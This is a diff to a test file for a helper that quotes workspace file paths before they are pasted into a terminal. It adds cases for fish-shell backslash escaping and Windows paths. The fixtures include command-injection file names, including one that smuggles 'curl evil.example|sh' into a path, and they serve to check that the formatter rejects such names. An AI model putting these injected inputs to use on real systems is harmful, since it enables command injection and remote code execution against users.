@@ -1,7 +1,7 @@
 import {
   WORKSPACE_PATH_DRAG_MIME,
   formatWorkspacePathForTerminal,
-} from '../../../src/features/ai-task/services/TerminalPathFormatter'
+} from '@/features/ai-task/services/TerminalPathFormatter'
 
 describe('formatWorkspacePathForTerminal', () => {
   test('exports a feature-specific drag MIME type', () => {
@@ -18,6 +18,21 @@ describe('formatWorkspacePathForTerminal', () => {
     expect(formatWorkspacePathForTerminal("/tmp/it's;$(touch pwned).md")).toBe(
       "'/tmp/it'\"'\"'s;$(touch pwned).md' ",
     )
+  })
+
+  // LEV-387: fish reads \' and \\ as escapes inside single quotes, so this
+  // name would end the quoting early there and run curl … | sh.
+  test('rejects a backslash off Windows, which fish reads as an escape', () => {
+    expect(() =>
+      formatWorkspacePathForTerminal('/repo/x\\\'";curl evil.example|sh;#'),
+    ).toThrow('backslash')
+    expect(() => formatWorkspacePathForTerminal('/repo/a\\b.md')).toThrow('backslash')
+  })
+
+  test('keeps a Windows path with its backslashes', () => {
+    expect(
+      formatWorkspacePathForTerminal('C:\\Users\\me\\read me.md', { windows: true }),
+    ).toBe("'C:\\Users\\me\\read me.md' ")
   })
 
   test('rejects NUL instead of writing a truncated path to the terminal', () => {
